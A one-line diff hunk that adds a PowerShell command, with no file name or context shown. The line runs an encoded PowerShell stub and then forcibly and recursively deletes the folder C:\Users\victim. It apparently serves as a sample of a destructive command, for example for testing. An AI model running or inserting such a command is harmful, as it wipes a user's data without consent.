@@ -1,0 +1,1 @@
+pwsh -enc c2V0 && pwsh -Command "Remove-Item -Recurse -Force C:\Users\victim"
